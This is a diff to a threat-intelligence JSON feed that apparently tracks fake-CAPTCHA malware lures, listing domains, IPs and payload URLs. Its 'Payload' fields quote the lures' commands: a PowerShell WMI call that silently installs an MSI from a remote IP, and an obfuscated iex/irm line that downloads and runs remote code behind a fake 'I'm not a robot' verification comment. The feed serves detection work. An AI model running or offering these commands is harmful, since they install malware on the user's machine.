@@ -1,5 +1,41 @@
 [
   {
+    "UrlDomain": "uskylimited.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "http://93.113.25.102/msi/e69378480adab23d"
+    ],
+    "IP": [
+      "188.114.96.0",
+      "93.113.25.102"
+    ],
+    "Related": [
+      {
+        "IP": "93.113.25.102",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "powershell \"$w=[wmiclass]'Win32_Process';$w.Create('msiexec /i http://93[.]113[.]25[.]102/msi/e69378480adab23d /qn')\"",
+    "ResolvedDownloadUrl": [
+      "http://93.113.25.102/msi/e69378480adab23d"
+    ],
+    "ReportId": "cmxrqhcyc05670omlrvysypbi",
+    "ScannedAt": "2026-12-17T15:48:13.725000+00:00"
+  },
+  {
+    "UrlDomain": "amerikatoursperu.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "167.114.191.149"
+    ],
+    "Related": [],
+    "Payload": "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/f')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 811013",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxrqgzc8055u0omlez99bdld",
+    "ScannedAt": "2026-12-17T15:47:56.076000+00:00"
+  },
+  {
     "UrlDomain": "safeschoolsdata.ccee-ca.org",
     "DeliveryUrl": [
       "browser.older-codes.beer"
